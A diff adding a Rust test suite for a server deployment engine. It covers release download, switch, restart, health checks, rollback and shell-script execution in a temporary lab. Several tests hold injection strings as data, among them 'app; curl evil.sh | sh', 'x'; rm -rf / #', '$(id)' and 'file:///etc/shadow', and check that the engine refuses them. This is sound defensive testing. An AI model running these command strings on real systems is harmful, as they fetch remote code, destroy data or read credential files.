@@ -1,0 +1,1244 @@
+use std::path::{Path, PathBuf};
+use std::sync::atomic::{AtomicU32, Ordering};
+
+use super::*;
+use crate::health::{FakeHealth, FakeHealthChecker};
+use crate::runner::{FakeResponse, FakeRunner, LocalRunner};
+use crate::step::{StepEvent, StepStatus};
+
+const NEW: &str = "1111111aaaaaaa";
+const OLD: &str = "0000000bbbbbbb";
+
+fn server(user: &str) -> ServerTarget {
+    ServerTarget {
+        host: "203.0.113.10".into(),
+        port: 22,
+        user: user.into(),
+        key_path: "/tmp/key".into(),
+    }
+}
+
+fn site(runtime: Runtime) -> SiteTarget {
+    SiteTarget {
+        domain: "example.com".into(),
+        runtime,
+        binary_name: "example-app".into(),
+        base_dir: "/home/sokmo/example-com".into(),
+        port: 8000,
+        health_path: "/up".into(),
+        aliases: Vec::new(),
+        www_redirect: false,
+        workers: crate::target::Workers::default(),
+    }
+}
+
+fn release(sha: &str) -> Release {
+    Release {
+        sha: sha.into(),
+        artifact_url: "https://artifacts.example.net/a.zip?sig=s3cret".into(),
+    }
+}
+
+fn plan(runtime: Runtime) -> DeployPlan {
+    DeployPlan::new(&server("sokmo"), site(runtime), release(NEW), DeployOptions::default()).unwrap()
+}
+
+/// A fake server where the switch replaces `OLD`.
+fn fake_server() -> FakeRunner {
+    let runner = FakeRunner::new();
+    runner.on_key(
+        "deploy.switch",
+        FakeResponse::ok()
+            .stdout(format!("sokmo:previous={OLD}"))
+            .stdout("sokmo:switched")
+            .stdout("current now points"),
+    );
+    runner
+}
+
+fn finished(events: &[StepEvent]) -> Vec<(&'static str, StepStatus)> {
+    events
+        .iter()
+        .filter_map(|event| match event {
+            StepEvent::Finished { key, status, .. } => Some((*key, *status)),
+            _ => None,
+        })
+        .collect()
+}
+
+#[tokio::test(start_paused = true)]
+async fn happy_path_runs_every_step_in_order() {
+    let runner = fake_server();
+    let health = FakeHealthChecker::always(200);
+    let mut events = Vec::new();
+    let outcome = run_deploy(&plan(Runtime::Rust), &runner, &health, &mut |e| events.push(e)).await;
+
+    assert_eq!(
+        outcome,
+        DeployOutcome::Succeeded {
+            sha: NEW.into(),
+            previous: Some(OLD.into())
+        }
+    );
+    assert_eq!(outcome.status(), "succeeded");
+    assert_eq!(
+        runner.keys(),
+        [
+            "deploy.download",
+            "deploy.link_shared",
+            "deploy.migrate",
+            "deploy.switch",
+            "deploy.restart",
+            "deploy.schedule_interrupt"
+        ]
+    );
+    // Three answers of 200 in a row.
+    assert_eq!(health.requests(), ["https://example.com/up"; 3]);
+    use StepStatus::{Ok as Passed, Skipped};
+    assert_eq!(
+        finished(&events),
+        [
+            ("download", Passed),
+            ("link_shared", Passed),
+            ("migrate", Passed),
+            ("switch", Passed),
+            ("restart", Passed),
+            ("schedule_interrupt", Passed),
+            ("health_check", Passed),
+            ("rollback", Skipped),
+        ]
+    );
+    // Control lines are read by the engine, not shown.
+    assert!(
+        !events
+            .iter()
+            .any(|e| matches!(e, StepEvent::Output { line, .. } if line.text.starts_with("sokmo:")))
+    );
+    // Every step that ran reported Started first.
+    let started = events.iter().filter(|e| matches!(e, StepEvent::Started { .. })).count();
+    assert_eq!(started, 7);
+}
+
+#[tokio::test(start_paused = true)]
+async fn a_failed_migration_never_switches() {
+    let runner = fake_server();
+    runner.on_key(
+        "deploy.migrate",
+        FakeResponse::exit(1).stderr("SQLSTATE[42P01]: relation missing"),
+    );
+    let health = FakeHealthChecker::always(200);
+    let mut events = Vec::new();
+    let outcome = run_deploy(&plan(Runtime::Rust), &runner, &health, &mut |e| events.push(e)).await;
+
+    let DeployOutcome::Failed { step, reason, live } = outcome else {
+        panic!("expected a failure")
+    };
+    assert_eq!(step, keys::MIGRATE);
+    assert_eq!(live, LiveRelease::Unchanged);
+    assert!(reason.contains("exit status 1"), "{reason}");
+    assert!(reason.contains("relation missing"), "{reason}");
+    assert_eq!(
+        runner.keys(),
+        ["deploy.download", "deploy.link_shared", "deploy.migrate"]
+    );
+    assert!(health.requests().is_empty());
+    let statuses = finished(&events);
+    assert_eq!(statuses[2], ("migrate", StepStatus::Failed));
+    assert!(statuses[3..].iter().all(|(_, status)| *status == StepStatus::Skipped));
+    assert_eq!(statuses.len(), 8);
+}
+
+#[tokio::test(start_paused = true)]
+async fn a_failed_health_check_rolls_back_after_30_seconds() {
+    let runner = fake_server();
+    let health = FakeHealthChecker::new([FakeHealth::Error("connection refused".into()), FakeHealth::Status(502)]);
+    let mut events = Vec::new();
+    let started = Instant::now();
+    let outcome = run_deploy(&plan(Runtime::Rust), &runner, &health, &mut |e| events.push(e)).await;
+
+    let DeployOutcome::RolledBack { step, reason, restored } = outcome.clone() else {
+        panic!("expected a rollback, got {outcome:?}")
+    };
+    assert_eq!(outcome.status(), "rolled_back");
+    assert_eq!(step, keys::HEALTH_CHECK);
+    assert_eq!(restored, OLD);
+    assert!(reason.contains("did not answer 200 within 30 seconds"), "{reason}");
+    assert!(reason.contains("answered 502"), "{reason}");
+    let waited = started.elapsed();
+    assert!(
+        waited >= Duration::from_secs(28) && waited <= Duration::from_secs(31),
+        "{waited:?}"
+    );
+    assert_eq!(health.requests().len(), 15);
+
+    let history = runner.history();
+    let rollback = history.last().unwrap();
+    assert_eq!(rollback.key, "deploy.rollback");
+    assert!(rollback.script.contains(OLD));
+    assert!(rollback.script.contains("mv -T -- current.sokmo-new current"));
+    assert!(
+        rollback
+            .script
+            .contains("sudo -n systemctl restart 'example-com-web.service' 'example-com-worker@1.service'")
+    );
+    assert_eq!(finished(&events).last(), Some(&("rollback", StepStatus::Ok)));
+}
+
+#[tokio::test(start_paused = true)]
+async fn a_failed_restart_rolls_back_without_a_health_check() {
+    let runner = fake_server();
+    runner.on_key(
+        "deploy.restart",
+        FakeResponse::exit(1).stderr("Job for example.com-web.service failed."),
+    );
+    let health = FakeHealthChecker::always(200);
+    let mut events = Vec::new();
+    let outcome = run_deploy(&plan(Runtime::Rust), &runner, &health, &mut |e| events.push(e)).await;
+
+    assert!(
+        matches!(outcome, DeployOutcome::RolledBack { step: "restart", .. }),
+        "{outcome:?}"
+    );
+    assert!(health.requests().is_empty());
+    let statuses = finished(&events);
+    assert_eq!(statuses[5], ("schedule_interrupt", StepStatus::Skipped));
+    assert_eq!(statuses[6], ("health_check", StepStatus::Skipped));
+}
+
+#[tokio::test(start_paused = true)]
+async fn a_first_deploy_that_fails_after_the_switch_reports_the_new_release_live() {
+    let runner = FakeRunner::new();
+    runner.on_key(
+        "deploy.switch",
+        FakeResponse::ok().stdout("sokmo:previous=").stdout("sokmo:switched"),
+    );
+    let health = FakeHealthChecker::always(500);
+    let outcome = run_deploy(&plan(Runtime::Go), &runner, &health, &mut |_| {}).await;
+
+    assert!(matches!(
+        outcome,
+        DeployOutcome::Failed {
+            step: "health_check",
+            live: LiveRelease::New,
+            ..
+        }
+    ));
+    assert!(!runner.keys().contains(&"deploy.rollback".to_owned()));
+}
+
+#[tokio::test(start_paused = true)]
+async fn a_failed_rollback_is_reported() {
+    let runner = fake_server();
+    // The rollback renamed `current`, then the restart failed: either release may be running.
+    runner.on_key(
+        "deploy.rollback",
+        FakeResponse::exit(1).stdout("sokmo:switched").stderr("disk full"),
+    );
+    let health = FakeHealthChecker::always(503);
+    let outcome = run_deploy(&plan(Runtime::Rust), &runner, &health, &mut |_| {}).await;
+
+    let DeployOutcome::Failed { live, reason, .. } = outcome else {
+        panic!("expected a failure")
+    };
+    assert_eq!(live, LiveRelease::Unknown);
+    assert!(
+        reason.contains("The rollback also failed") && reason.contains("disk full"),
+        "{reason}"
+    );
+}
+
+#[tokio::test(start_paused = true)]
+async fn a_switch_that_fails_before_the_rename_leaves_current_alone() {
+    let runner = FakeRunner::new();
+    runner.on_key(
+        "deploy.switch",
+        FakeResponse::exit(1).stderr("Release was not downloaded completely"),
+    );
+    let outcome = run_deploy(
+        &plan(Runtime::Rust),
+        &runner,
+        &FakeHealthChecker::always(200),
+        &mut |_| {},
+    )
+    .await;
+    assert!(matches!(
+        outcome,
+        DeployOutcome::Failed {
+            step: "switch",
+            live: LiveRelease::Unchanged,
+            ..
+        }
+    ));
+    assert_eq!(runner.keys().len(), 4);
+}
+
+#[tokio::test(start_paused = true)]
+async fn a_strange_previous_release_name_is_never_used() {
+    let runner = FakeRunner::new();
+    runner.on_key(
+        "deploy.switch",
+        FakeResponse::ok()
+            .stdout("sokmo:previous=x'; rm -rf / #")
+            .stdout("sokmo:switched"),
+    );
+    let outcome = run_deploy(
+        &plan(Runtime::Rust),
+        &runner,
+        &FakeHealthChecker::always(500),
+        &mut |_| {},
+    )
+    .await;
+    assert!(matches!(
+        outcome,
+        DeployOutcome::Failed {
+            live: LiveRelease::New,
+            ..
+        }
+    ));
+    assert!(
+        runner
+            .history()
+            .iter()
+            .all(|command| !command.script.contains("rm -rf / #"))
+    );
+}
+
+#[tokio::test(start_paused = true)]
+async fn a_health_check_that_recovers_passes() {
+    let runner = fake_server();
+    let health = FakeHealthChecker::new([
+        FakeHealth::Status(502),
+        FakeHealth::Status(502),
+        FakeHealth::Status(200),
+    ]);
+    let outcome = run_deploy(&plan(Runtime::Rust), &runner, &health, &mut |_| {}).await;
+    assert!(matches!(outcome, DeployOutcome::Succeeded { .. }));
+    assert_eq!(health.requests().len(), 5);
+}
+
+#[test]
+fn the_plan_has_8_steps_and_hides_the_signed_url() {
+    let plan = plan(Runtime::Rust);
+    let keys: Vec<_> = plan.steps().iter().map(|step| (step.position, step.key)).collect();
+    assert_eq!(
+        keys,
+        [
+            (1, "download"),
+            (2, "link_shared"),
+            (3, "migrate"),
+            (4, "switch"),
+            (5, "restart"),
+            (6, "schedule_interrupt"),
+            (7, "health_check"),
+            (8, "rollback")
+        ]
+    );
+    for step in plan.steps() {
+        assert!(!step.command.contains("s3cret"), "{}", step.command);
+    }
+    let download = plan.command("download").unwrap();
+    assert!(!download.display.contains("s3cret"));
+    assert!(!format!("{download:?}").contains("s3cret"));
+    // The signed URL reaches curl on standard input, never on a command line, where any user on
+    // the server (or on the panel's host, through the ssh arguments) could read it with `ps`.
+    assert!(!download.script.contains("s3cret"), "{}", download.script);
+    let stdin = String::from_utf8(download.stdin.clone().expect("the URL on stdin")).unwrap();
+    assert_eq!(stdin, "url = \"https://artifacts.example.net/a.zip?sig=s3cret\"\n");
+    assert!(download.script.contains("--proto '=https'"));
+    assert!(download.script.contains("--config -"));
+}
+
+#[test]
+fn rust_and_go_differ_where_the_guides_do() {
+    let rust = plan(Runtime::Rust);
+    let go = plan(Runtime::Go);
+    assert!(rust.command("download").unwrap().script.contains("resources/views"));
+    assert!(!go.command("download").unwrap().script.contains("resources/views"));
+    assert!(!rust.command("restart").unwrap().script.contains("queue:restart"));
+    assert!(
+        go.command("restart")
+            .unwrap()
+            .script
+            .contains("\"./$bin\" queue:restart")
+    );
+    assert!(
+        go.command("restart")
+            .unwrap()
+            .display
+            .starts_with("./example-app queue:restart; ")
+    );
+    assert!(go.rollback_command(OLD).unwrap().script.contains("queue:restart"));
+}
+
+#[test]
+fn root_does_not_use_sudo() {
+    let plan = DeployPlan::new(
+        &server("root"),
+        site(Runtime::Rust),
+        release(NEW),
+        DeployOptions::default(),
+    )
+    .unwrap();
+    let script = &plan.command("restart").unwrap().script;
+    assert!(script.contains("\nsystemctl restart"));
+    assert!(!script.contains("sudo"));
+    // File work and app commands drop to the sokmo user, so the site stays owned by it.
+    for key in ["download", "link_shared", "migrate", "switch", "schedule_interrupt"] {
+        let script = &plan.command(key).unwrap().script;
+        assert!(
+            script.starts_with("set -eu\nexec runuser -u sokmo -- sh -c '"),
+            "{key}: {script}"
+        );
+    }
+    let go = DeployPlan::new(
+        &server("root"),
+        site(Runtime::Go),
+        release(NEW),
+        DeployOptions::default(),
+    )
+    .unwrap();
+    assert!(
+        go.command("restart")
+            .unwrap()
+            .script
+            .contains("runuser -u sokmo -- sh -c ")
+    );
+    let rollback = plan.rollback_command(OLD).unwrap().script;
+    assert!(
+        rollback.starts_with("set -eu\nrunuser -u sokmo -- sh -c '"),
+        "{rollback}"
+    );
+    assert!(rollback.contains("\nsystemctl restart 'example-com-web.service'"));
+}
+
+#[test]
+fn php_is_refused_clearly() {
+    let error = DeployPlan::new(
+        &server("sokmo"),
+        site(Runtime::Php),
+        release(NEW),
+        DeployOptions::default(),
+    )
+    .unwrap_err();
+    assert!(matches!(error, PlanError::UnsupportedRuntime(Runtime::Php)));
+    assert!(error.to_string().contains("not supported in Sokmo v0.1"));
+    assert!(RollbackPlan::new(&server("sokmo"), site(Runtime::Php), OLD, DeployOptions::default()).is_err());
+}
+
+#[test]
+fn malicious_input_never_becomes_a_plan() {
+    let options = DeployOptions::default;
+    let bad_sites = [
+        SiteTarget {
+            domain: "example.com; reboot".into(),
+            ..site(Runtime::Rust)
+        },
+        SiteTarget {
+            base_dir: "/home/sokmo/x/../../etc".into(),
+            ..site(Runtime::Rust)
+        },
+        SiteTarget {
+            base_dir: "/home/sokmo/$(id)".into(),
+            ..site(Runtime::Rust)
+        },
+        SiteTarget {
+            binary_name: "app; curl evil.sh | sh".into(),
+            ..site(Runtime::Rust)
+        },
+        SiteTarget {
+            health_path: "/up`id`".into(),
+            ..site(Runtime::Rust)
+        },
+    ];
+    for bad in bad_sites {
+        assert!(
+            DeployPlan::new(&server("sokmo"), bad.clone(), release(NEW), options()).is_err(),
+            "{bad:?}"
+        );
+    }
+    for sha in ["$(reboot)", "abc", "../../x", "1111111aaaaaaa\n"] {
+        assert!(
+            DeployPlan::new(&server("sokmo"), site(Runtime::Rust), release(sha), options()).is_err(),
+            "{sha:?}"
+        );
+        assert!(
+            RollbackPlan::new(&server("sokmo"), site(Runtime::Rust), sha, options()).is_err(),
+            "{sha:?}"
+        );
+    }
+    let file_url = Release {
+        sha: NEW.into(),
+        artifact_url: "file:///etc/shadow".into(),
+    };
+    assert!(DeployPlan::new(&server("sokmo"), site(Runtime::Rust), file_url, options()).is_err());
+    let keep_one = DeployOptions {
+        keep_releases: 1,
+        ..options()
+    };
+    assert!(DeployPlan::new(&server("sokmo"), site(Runtime::Rust), release(NEW), keep_one).is_err());
+    assert!(plan(Runtime::Rust).rollback_command("x' #").is_err());
+}
+
+#[test]
+fn deploys_can_run_on_a_multithreaded_runtime() {
+    fn assert_send<T: Send>(_: &T) {}
+    let plan = plan(Runtime::Rust);
+    let runner = FakeRunner::new();
+    let health = FakeHealthChecker::always(200);
+    let mut observer = |_: StepEvent| {};
+    let future = run_deploy(&plan, &runner, &health, &mut observer);
+    assert_send(&future);
+}
+
+#[tokio::test(start_paused = true)]
+async fn a_manual_rollback_switches_restarts_and_checks() {
+    let runner = FakeRunner::new();
+    runner.on_key(
+        "deploy.switch",
+        FakeResponse::ok()
+            .stdout(format!("sokmo:previous={NEW}"))
+            .stdout("sokmo:switched"),
+    );
+    let plan = RollbackPlan::new(&server("sokmo"), site(Runtime::Rust), OLD, DeployOptions::default()).unwrap();
+    let outcome = run_rollback(&plan, &runner, &FakeHealthChecker::always(200), &mut |_| {}).await;
+    assert_eq!(
+        outcome,
+        RollbackOutcome::Succeeded {
+            sha: OLD.into(),
+            previous: Some(NEW.into())
+        }
+    );
+    assert_eq!(
+        runner.keys(),
+        ["deploy.switch", "deploy.restart", "deploy.schedule_interrupt"]
+    );
+    assert!(runner.history()[0].script.contains(&format!("sha='{OLD}'")));
+    // A manual rollback never runs migrations.
+    assert!(
+        runner
+            .history()
+            .iter()
+            .all(|command| !command.script.contains("migrate"))
+    );
+
+    let failing = FakeRunner::new();
+    failing.on_key("deploy.switch", FakeResponse::exit(1).stderr("Release has no binary"));
+    let outcome = run_rollback(&plan, &failing, &FakeHealthChecker::always(200), &mut |_| {}).await;
+    assert!(matches!(
+        outcome,
+        RollbackOutcome::Failed {
+            step: "switch",
+            switched: false,
+            ..
+        }
+    ));
+}
+
+// ---------------------------------------------------------------------------------------------
+// The scripts themselves, run with `sh` against a temporary directory.
+// ---------------------------------------------------------------------------------------------
+
+/// A temporary site with stub `systemctl`, `sudo` and `mv` programs, and a fake app binary that
+/// logs each command it gets.
+struct Lab {
+    root: PathBuf,
+    path: String,
+}
+
+impl Lab {
+    fn new(name: &str) -> Self {
+        static COUNTER: AtomicU32 = AtomicU32::new(0);
+        let unique = format!(
+            "sokmo-engine-{name}-{}-{}",
+            std::process::id(),
+            COUNTER.fetch_add(1, Ordering::SeqCst)
+        );
+        let root = std::env::temp_dir().canonicalize().unwrap().join(unique);
+        let _ = std::fs::remove_dir_all(&root);
+        for dir in ["bin", "site/shared", "artifacts"] {
+            std::fs::create_dir_all(root.join(dir)).unwrap();
+        }
+        std::fs::write(root.join("site/shared/.env"), "APP_ENV=production\nAPP_KEY=\n").unwrap();
+        let log = root.join("log");
+        write_exec(
+            &root.join("bin/sudo"),
+            "#!/bin/sh\n[ \"$1\" = -n ] && shift\nexec \"$@\"\n",
+        );
+        write_exec(
+            &root.join("bin/systemctl"),
+            &format!(
+                "#!/bin/sh\necho \"systemctl $*\" >> '{log}'\n[ -f '{flag}' ] && exit 1\nexit 0\n",
+                log = log.display(),
+                flag = root.join("fail-systemctl").display()
+            ),
+        );
+        // GNU mv has -T. BSD mv (macOS) gets the same effect from -h.
+        write_exec(
+            &root.join("bin/mv"),
+            "#!/bin/sh\nif [ \"$1\" = -T ]; then\n  shift\n  if /bin/mv --version >/dev/null 2>&1; then exec /bin/mv -T \"$@\"; fi\n  exec /bin/mv -h \"$@\"\nfi\nexec /bin/mv \"$@\"\n",
+        );
+        // runuser -u sokmo -- sh -c '...': log the switch of user, then run the command as is.
+        write_exec(
+            &root.join("bin/runuser"),
+            &format!(
+                "#!/bin/sh\necho \"runuser $1 $2\" >> '{log}'\nshift 3\nexec \"$@\"\n",
+                log = log.display()
+            ),
+        );
+        // Ubuntu's /bin/sh is dash, which is stricter than bash; run the scripts with it when
+        // this machine has it (macOS ships /bin/dash).
+        if Path::new("/bin/dash").exists() {
+            std::os::unix::fs::symlink("/bin/dash", root.join("bin/sh")).unwrap();
+        }
+        let path = format!("{}:/usr/bin:/bin:/usr/sbin:/sbin", root.join("bin").display());
+        Self { root, path }
+    }
+
+    fn site(&self, runtime: Runtime) -> SiteTarget {
+        SiteTarget {
+            base_dir: self.root.join("site").display().to_string(),
+            ..site(runtime)
+        }
+    }
+
+    fn runner(&self) -> LocalRunner {
+        LocalRunner::new().with_path(&self.path)
+    }
+
+    /// Builds `artifacts/<sha>.tar.gz` holding the app, `public/` and, for Rust, the views.
+    fn artifact(&self, sha: &str, runtime: Runtime, with_binary: bool) -> Release {
+        let staging = self.root.join("staging").join(sha);
+        std::fs::create_dir_all(staging.join("public/build")).unwrap();
+        std::fs::write(staging.join("public/build/app.js"), sha).unwrap();
+        if runtime == Runtime::Rust {
+            std::fs::create_dir_all(staging.join("resources/views")).unwrap();
+            std::fs::write(staging.join("resources/views/app.html"), "<div id=app></div>").unwrap();
+        }
+        if with_binary {
+            let app = format!(
+                "#!/bin/sh\necho \"{sha} $*\" >> '{log}'\n\
+                 case \"$1\" in\n\
+                   migrate) [ -f '{fail}' ] && {{ echo 'SQLSTATE[42P01]' >&2; exit 1; }} ;;\n\
+                   key:generate) echo 'base64:dGVzdC1rZXktMzItYnl0ZXMtbG9uZy1lbm91Z2g=' ;;\n\
+                   schedule:interrupt|queue:restart) [ -f '{signals}' ] && {{ echo 'cache store `null` keeps nothing' >&2; exit 1; }} ;;\n\
+                 esac\nexit 0\n",
+                log = self.root.join("log").display(),
+                fail = self.root.join("fail-migrate").display(),
+                signals = self.root.join("fail-signals").display(),
+            );
+            write_exec(&staging.join("example-app"), &app);
+        }
+        let artifact = self.root.join("artifacts").join(format!("{sha}.tar.gz"));
+        let status = std::process::Command::new("tar")
+            .arg("-czf")
+            .arg(&artifact)
+            .arg("-C")
+            .arg(&staging)
+            .arg(".")
+            .status()
+            .unwrap();
+        assert!(status.success());
+        Release {
+            sha: sha.into(),
+            artifact_url: format!("file://{}", artifact.display()),
+        }
+    }
+
+    fn plan(&self, runtime: Runtime, release: Release, options: DeployOptions) -> DeployPlan {
+        self.plan_as("sokmo", runtime, release, options)
+    }
+
+    fn plan_as(&self, user: &str, runtime: Runtime, release: Release, options: DeployOptions) -> DeployPlan {
+        DeployPlan::build(&server(user), self.site(runtime), release, options, true).unwrap()
+    }
+
+    fn current(&self) -> String {
+        std::fs::read_link(self.root.join("site/current"))
+            .unwrap()
+            .display()
+            .to_string()
+    }
+
+    fn releases(&self) -> Vec<String> {
+        let mut names: Vec<String> = std::fs::read_dir(self.root.join("site/releases"))
+            .unwrap()
+            .map(|entry| entry.unwrap().file_name().to_string_lossy().into_owned())
+            .filter(|name| !name.starts_with('.'))
+            .collect();
+        names.sort();
+        names
+    }
+
+    fn log(&self) -> String {
+        std::fs::read_to_string(self.root.join("log")).unwrap_or_default()
+    }
+}
+
+impl Drop for Lab {
+    fn drop(&mut self) {
+        let _ = std::fs::remove_dir_all(&self.root);
+    }
+}
+
+fn write_exec(path: &Path, contents: &str) {
+    use std::os::unix::fs::PermissionsExt;
+    std::fs::write(path, contents).unwrap();
+    std::fs::set_permissions(path, std::fs::Permissions::from_mode(0o755)).unwrap();
+}
+
+fn sha(n: usize) -> String {
+    format!("{n:07x}abcdef")
+}
+
+#[tokio::test]
+async fn real_scripts_deploy_link_switch_and_keep_5_releases() {
+    let lab = Lab::new("keep5");
+    let runner = lab.runner();
+    let health = FakeHealthChecker::always(200);
+    for n in 1..=7 {
+        let release = lab.artifact(&sha(n), Runtime::Rust, true);
+        let plan = lab.plan(Runtime::Rust, release, fast());
+        let mut lines = Vec::new();
+        let outcome = run_deploy(&plan, &runner, &health, &mut |e| lines.push(e)).await;
+        let expected_previous = (n > 1).then(|| sha(n - 1));
+        assert_eq!(
+            outcome,
+            DeployOutcome::Succeeded {
+                sha: sha(n),
+                previous: expected_previous
+            },
+            "deploy {n}: {lines:#?}"
+        );
+        assert_eq!(lab.current(), format!("releases/{}", sha(n)));
+        // Distinct modification times keep the "newest 5" order unambiguous.
+        tokio::time::sleep(Duration::from_millis(20)).await;
+    }
+
+    let kept = lab.releases();
+    assert_eq!(kept, (3..=7).map(sha).collect::<Vec<_>>());
+
+    let release = lab.root.join("site/current");
+    assert!(release.join("example-app").is_file());
+    assert!(release.join("resources/views/app.html").is_file());
+    assert_eq!(
+        std::fs::read_link(release.join("storage")).unwrap(),
+        lab.root.join("site/shared/storage")
+    );
+    assert_eq!(
+        std::fs::read_link(release.join(".env")).unwrap(),
+        lab.root.join("site/shared/.env")
+    );
+
+    // APP_KEY was generated once, on the first deploy, and the file is private.
+    let env = std::fs::read_to_string(lab.root.join("site/shared/.env")).unwrap();
+    assert_eq!(env.matches("APP_KEY=").count(), 1, "{env}");
+    assert!(env.contains("APP_KEY=base64:dGVzdC1rZXktMzItYnl0ZXMtbG9uZy1lbm91Z2g="));
+    assert!(env.contains("APP_ENV=production"));
+    use std::os::unix::fs::PermissionsExt;
+    let mode = std::fs::metadata(lab.root.join("site/shared/.env"))
+        .unwrap()
+        .permissions()
+        .mode();
+    assert_eq!(mode & 0o777, 0o600);
+
+    let log = lab.log();
+    assert_eq!(log.matches("key:generate --show").count(), 1, "{log}");
+    assert_eq!(log.matches("migrate --force").count(), 7);
+    assert_eq!(log.matches("schedule:interrupt").count(), 7);
+    assert_eq!(
+        log.matches("systemctl restart site-web.service site-worker@1.service")
+            .count(),
+        7
+    );
+    assert!(!log.contains("queue:restart"));
+}
+
+#[tokio::test]
+async fn real_scripts_keep_current_when_migrate_fails() {
+    let lab = Lab::new("migrate");
+    let runner = lab.runner();
+    let health = FakeHealthChecker::always(200);
+    let first = lab.plan(Runtime::Go, lab.artifact(&sha(1), Runtime::Go, true), fast());
+    assert!(matches!(
+        run_deploy(&first, &runner, &health, &mut |_| {}).await,
+        DeployOutcome::Succeeded { .. }
+    ));
+    assert!(lab.log().contains("queue:restart"));
+
+    std::fs::write(lab.root.join("fail-migrate"), "").unwrap();
+    let second = lab.plan(Runtime::Go, lab.artifact(&sha(2), Runtime::Go, true), fast());
+    let outcome = run_deploy(&second, &runner, &health, &mut |_| {}).await;
+    let DeployOutcome::Failed { step, reason, live } = outcome else {
+        panic!("expected a failure")
+    };
+    assert_eq!((step, live), ("migrate", LiveRelease::Unchanged));
+    assert!(reason.contains("SQLSTATE[42P01]"), "{reason}");
+    assert_eq!(lab.current(), format!("releases/{}", sha(1)));
+}
+
+#[tokio::test]
+async fn real_scripts_roll_back_when_the_health_check_fails() {
+    let lab = Lab::new("rollback");
+    let runner = lab.runner();
+    let fast = fast();
+    let first = lab.plan(Runtime::Rust, lab.artifact(&sha(1), Runtime::Rust, true), fast.clone());
+    let up = FakeHealthChecker::always(200);
+    assert!(matches!(
+        run_deploy(&first, &runner, &up, &mut |_| {}).await,
+        DeployOutcome::Succeeded { .. }
+    ));
+
+    let second = lab.plan(Runtime::Rust, lab.artifact(&sha(2), Runtime::Rust, true), fast);
+    let down = FakeHealthChecker::always(502);
+    let outcome = run_deploy(&second, &runner, &down, &mut |_| {}).await;
+    assert_eq!(
+        outcome,
+        DeployOutcome::RolledBack {
+            step: "health_check",
+            reason: "https://example.com/up did not answer 200 within 1 seconds (last: answered 502)".into(),
+            restored: sha(1),
+        }
+    );
+    assert_eq!(lab.current(), format!("releases/{}", sha(1)));
+    // Restarted for the deploy, then again for the rollback.
+    assert_eq!(lab.log().matches("systemctl restart").count(), 3);
+    // The failed release stays on the server for inspection.
+    assert_eq!(lab.releases(), [sha(1), sha(2)]);
+}
+
+#[tokio::test]
+async fn real_scripts_never_switch_to_an_incomplete_release() {
+    let lab = Lab::new("incomplete");
+    let runner = lab.runner();
+    let health = FakeHealthChecker::always(200);
+    let first = lab.plan(Runtime::Rust, lab.artifact(&sha(1), Runtime::Rust, true), fast());
+    assert!(matches!(
+        run_deploy(&first, &runner, &health, &mut |_| {}).await,
+        DeployOutcome::Succeeded { .. }
+    ));
+
+    let broken = lab.plan(Runtime::Rust, lab.artifact(&sha(2), Runtime::Rust, false), fast());
+    let outcome = run_deploy(&broken, &runner, &health, &mut |_| {}).await;
+    let DeployOutcome::Failed { step, reason, live } = outcome else {
+        panic!("expected a failure")
+    };
+    assert_eq!((step, live), ("download", LiveRelease::Unchanged));
+    assert!(reason.contains("no file named example-app"), "{reason}");
+    assert_eq!(lab.releases(), [sha(1)]);
+    assert_eq!(lab.current(), format!("releases/{}", sha(1)));
+
+    // A missing artifact fails the download too.
+    let missing = Release {
+        sha: sha(3),
+        artifact_url: format!("file://{}", lab.root.join("artifacts/nope.tar.gz").display()),
+    };
+    let plan = lab.plan(Runtime::Rust, missing, fast());
+    let outcome = run_deploy(&plan, &runner, &health, &mut |_| {}).await;
+    assert!(
+        matches!(outcome, DeployOutcome::Failed { step: "download", .. }),
+        "{outcome:?}"
+    );
+    assert_eq!(lab.current(), format!("releases/{}", sha(1)));
+}
+
+#[tokio::test]
+async fn real_scripts_unpack_a_github_artifact_zip() {
+    if std::process::Command::new("zip").arg("-v").output().is_err() {
+        eprintln!("zip is not installed; skipping");
+        return;
+    }
+    let lab = Lab::new("zip");
+    let tarball = lab.artifact(&sha(1), Runtime::Rust, true);
+    let tar_path = tarball.artifact_url.trim_start_matches("file://").to_owned();
+    // GitHub wraps uploads in a zip; the Actions template puts one tarball inside.
+    let zip_path = lab.root.join("artifacts/release.zip");
+    let status = std::process::Command::new("zip")
+        .arg("-j")
+        .arg("-q")
+        .arg(&zip_path)
+        .arg(&tar_path)
+        .status()
+        .unwrap();
+    assert!(status.success());
+    let release = Release {
+        sha: sha(1),
+        artifact_url: format!("file://{}", zip_path.display()),
+    };
+    let plan = lab.plan(Runtime::Rust, release, fast());
+    let outcome = run_deploy(&plan, &lab.runner(), &FakeHealthChecker::always(200), &mut |_| {}).await;
+    assert!(matches!(outcome, DeployOutcome::Succeeded { .. }), "{outcome:?}");
+    assert!(lab.root.join("site/current/example-app").is_file());
+
+    // Redeploying the same sha reuses the complete release instead of downloading again.
+    let mut events = Vec::new();
+    let again = run_deploy(&plan, &lab.runner(), &FakeHealthChecker::always(200), &mut |e| {
+        events.push(e)
+    })
+    .await;
+    assert!(
+        matches!(again, DeployOutcome::Succeeded { previous: None, .. }),
+        "{again:?}"
+    );
+    assert!(
+        events
+            .iter()
+            .any(|e| matches!(e, StepEvent::Output { line, .. } if line.text.contains("already on the server")))
+    );
+}
+
+#[tokio::test]
+async fn real_scripts_roll_back_by_hand_to_a_kept_release() {
+    let lab = Lab::new("manual");
+    let runner = lab.runner();
+    let health = FakeHealthChecker::always(200);
+    for n in 1..=2 {
+        let plan = lab.plan(Runtime::Rust, lab.artifact(&sha(n), Runtime::Rust, true), fast());
+        assert!(matches!(
+            run_deploy(&plan, &runner, &health, &mut |_| {}).await,
+            DeployOutcome::Succeeded { .. }
+        ));
+    }
+    let plan = RollbackPlan::new(&server("sokmo"), lab.site(Runtime::Rust), &sha(1), fast()).unwrap();
+    let outcome = run_rollback(&plan, &runner, &health, &mut |_| {}).await;
+    assert_eq!(
+        outcome,
+        RollbackOutcome::Succeeded {
+            sha: sha(1),
+            previous: Some(sha(2))
+        }
+    );
+    assert_eq!(lab.current(), format!("releases/{}", sha(1)));
+    assert_eq!(lab.log().matches("migrate --force").count(), 2);
+
+    let gone = RollbackPlan::new(&server("sokmo"), lab.site(Runtime::Rust), &sha(9), fast()).unwrap();
+    let outcome = run_rollback(&gone, &runner, &health, &mut |_| {}).await;
+    assert!(
+        matches!(
+            outcome,
+            RollbackOutcome::Failed {
+                step: "switch",
+                switched: false,
+                ..
+            }
+        ),
+        "{outcome:?}"
+    );
+    assert_eq!(lab.current(), format!("releases/{}", sha(1)));
+}
+
+#[tokio::test]
